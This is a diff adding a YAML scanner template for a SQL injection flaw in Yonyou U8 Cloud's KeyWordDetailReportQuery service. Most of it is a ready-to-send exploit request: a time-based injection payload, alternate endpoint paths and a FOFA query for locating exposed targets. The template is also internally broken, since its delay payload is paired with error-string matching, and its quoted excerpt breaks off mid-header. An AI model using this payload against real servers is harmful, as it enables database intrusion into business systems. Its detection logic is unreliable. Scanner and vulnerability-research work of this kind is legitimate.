@@ -1,0 +1,117 @@
+Id:
+VulnIde: 'vuln-Tss-3977'
+Name: '用友U8 Cloud-KeyWordDetailReportQuery存在SQL注入漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/service/~ic/nc.itf.iufo.mobilereport.data.KeyWordDetailReportQuery'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.116 Safari/537.36
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      {"reportType":"1';waitfor delay '0:0:3'-- ","keyword":[]}
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】用友U8 Cloud-KeyWordDetailReportQuery存在SQL注入漏洞
+  
+  【复现要点（语料节选）】
+  %3Cbr%3E用友U8 Cloud-KeyWordDetailReportQuery存在SQL注入漏洞，当前文章暂无详细信息,具体详细信息请参考附件内容%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+   %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20240503/6635027a3eb8e.docx" title="渗透安全HackTwo-用友U8 Cloud-KeyWordDetailReportQuery存在SQL注入漏洞.docx"%3E渗透安全HackTwo-用友U8 Cloud-KeyWordDetailReportQuery存在SQL注入漏洞.docx%3C/a%3E %3C/img%3E
+  %3C/p%3E
+  %3Cbr%3E%3Cbr%3E
+  
+  用友U8 Cloud-KeyWordDetailReportQuery存在SQL注入漏洞
+  FOFA：app="用友-U8-Cloud"
+  POST /service/~iufo/nc.itf.iufo.mobilereport.data.KeyWordDetailReportQuery HTTP/1.1
+  Host: 
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.116 Safari/537.36
+  Content-Type: application/x-www-form-urlencoded
+  Content-Length: 0
+  {"reportType":"1';waitfor delay '0:0:3'-- ","keyword":[]}
+  或者用通用 ic 模块，当然 用友的路由把 service换成servlet也是可以的。
+  POST /service/~ic/nc.itf.iufo.mobilereport.data.KeyWordDetailReportQuery HTTP/1.1
+  Host: 
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.116 Safari/537.36
+  Content-Type: application/x-ww
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-2485）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=102485
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友U8 Cloud-KeyWordDetailReportQuery存在SQL注入漏洞
+    Description: |
+      【语料描述】用友U8 Cloud-KeyWordDetailReportQuery存在SQL注入漏洞
+      
+      【复现要点（语料节选）】
+      %3Cbr%3E用友U8 Cloud-KeyWordDetailReportQuery存在SQL注入漏洞，当前文章暂无详细信息,具体详细信息请参考附件内容%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+       %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20240503/6635027a3eb8e.docx" title="渗透安全HackTwo-用友U8 Cloud-KeyWordDetailReportQuery存在SQL注入漏洞.docx"%3E渗透安全HackTwo-用友U8 Cloud-KeyWordDetailReportQuery存在SQL注入漏洞.docx%3C/a%3E %3C/img%3E
+      %3C/p%3E
+      %3Cbr%3E%3Cbr%3E
+      
+      用友U8 Cloud-KeyWordDetailReportQuery存在SQL注入漏洞
+      FOFA：app="用友-U8-Cloud"
+      POST /service/~iufo/nc.itf.iufo.mobilereport.data.KeyWordDetailReportQuery HTTP/1.1
+      Host: 
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.116 Safari/537.36
+      Content-Type: application/x-www-form-urlencoded
+      Content-Length: 0
+      {"reportType":"1';waitfor delay '0:0:3'-- ","keyword":[]}
+      或者用通用 ic 模块，当然 用友的路由把 service换成servlet也是可以的。
+      POST /service/~ic/nc.itf.iufo.mobilereport.data.KeyWordDetailReportQuery HTTP/1.1
+      Host: 
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.116 Safari/537.36
+      Content-Type: application/x-ww
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-2485）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-2485)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-2485). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
